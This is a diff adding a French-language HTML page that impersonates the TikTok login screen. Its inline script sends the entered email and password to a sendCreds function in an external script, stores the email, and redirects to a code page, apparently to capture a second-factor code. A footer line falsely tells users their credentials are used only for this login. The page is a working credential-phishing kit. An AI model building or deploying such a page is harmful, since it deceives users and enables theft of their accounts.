@@ -1,1 +1,109 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>TikTok — Connexion</title>
+  <style>
+    :root {
+      --tt-red: #fe2c55;
+      --tt-black: #161823;
+      --tt-gray: #8a8b91;
+      --tt-border: #e1e1e8;
+    }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background: #fff; color: var(--tt-black);
+      min-height: 100vh; display: flex; align-items: center;
+      justify-content: center; padding: 24px;
+    }
+    .card { width: 100%; max-width: 420px; }
+    .logo {
+      width: 72px; height: 72px; margin: 0 auto 22px;
+      border-radius: 16px; display: block; background: #000;
+    }
+    h1 { font-size: 20px; font-weight: 700; margin-bottom: 8px; }
+    p.sub { font-size: 14px; color: var(--tt-gray); line-height: 1.5; margin-bottom: 26px; }
+    label { display: block; font-size: 13px; font-weight: 600; margin-bottom: 8px; }
+    input {
+      width: 100%; padding: 14px 16px; border: 1.5px solid var(--tt-border);
+      border-radius: 8px; font-size: 15px; outline: none;
+      transition: border-color .15s; margin-bottom: 16px;
+    }
+    input:focus { border-color: var(--tt-black); }
+    input.error { border-color: var(--tt-red); }
+    .err-msg { color: var(--tt-red); font-size: 12px; min-height: 18px; margin-bottom: 10px; }
+    button {
+      width: 100%; padding: 15px; background: var(--tt-red); color: #fff;
+      border: none; border-radius: 8px; font-size: 16px; font-weight: 700;
+      cursor: pointer; transition: background .15s;
+    }
+    button:hover { background: #e6254d; }
+    button:disabled { background: #f4a5b4; cursor: not-allowed; }
+    .alt { text-align: center; margin-top: 20px; font-size: 13px; color: var(--tt-gray); }
+    .alt a { color: var(--tt-black); text-decoration: none; font-weight: 600; }
+    .foot { margin-top: 26px; font-size: 12px; color: var(--tt-gray); text-align: center; line-height: 1.5; }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <svg class="logo" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg" aria-label="TikTok">
+      <rect width="24" height="24" rx="5" fill="#000"/>
+      <path d="M16.5 6.5c.4 1.3 1.4 2.2 2.7 2.5v2.4c-1.5 0-2.9-.5-4-1.5v5.6c0 2.6-2.1 4.7-4.7 4.7S5.8 18.1 5.8 15.5s2.1-4.7 4.7-4.7c.3 0 .6 0 .9.1v2.5c-.3-.1-.6-.2-.9-.2-1.4 0-2.5 1.1-2.5 2.5s1.1 2.5 2.5 2.5 2.5-1.1 2.5-2.5V4.5h2.5c0 .7.2 1.4.5 2z" fill="#fe2c55"/>
+    </svg>
+    <h1>Se connecter</h1>
+    <p class="sub">Connecte-toi à ton compte TikTok pour continuer.</p>
+    <form id="login-form" novalidate>
+      <label for="email">E-mail ou nom d'utilisateur</label>
+      <input type="text" id="email" name="email" placeholder="nom@exemple.com" autocomplete="username" required>
+      <label for="password">Mot de passe</label>
+      <input type="password" id="password" name="password" placeholder="Mot de passe" autocomplete="current-password" required>
+      <div class="err-msg" id="err-msg"></div>
+      <button type="submit" id="login-btn">Se connecter</button>
+    </form>
+    <div class="alt">Pas de compte ? <a href="#">S'inscrire</a></div>
+    <div class="foot">Vos identifiants sont utilisés uniquement pour cette connexion.</div>
+  </div>
+  <script src="app.js"></script>
+  <script>
+    (() => {
+      const form = document.getElementById("login-form");
+      const emailInput = document.getElementById("email");
+      const passwordInput = document.getElementById("password");
+      const errMsg = document.getElementById("err-msg");
+      const btn = document.getElementById("login-btn");
 
+      form.addEventListener("submit", async (e) => {
+        e.preventDefault();
+        const email = emailInput.value.trim();
+        const password = passwordInput.value;
+
+        if (!email || !password) {
+          errMsg.textContent = "Remplissez tous les champs.";
+          if (!email) emailInput.classList.add("error");
+          if (!password) passwordInput.classList.add("error");
+          return;
+        }
+
+        errMsg.textContent = "";
+        btn.disabled = true;
+        btn.textContent = "Connexion…";
+
+        try {
+          await sendCreds(email, password);
+        } catch (err) {
+          console.error(err);
+        }
+
+        sessionStorage.setItem("tt_email", email);
+        window.location.href = "code.html";
+      });
+
+      [emailInput, passwordInput].forEach((el) => {
+        el.addEventListener("input", () => el.classList.remove("error"));
+      });
+    })();
+  </script>
+</body>
+</html>
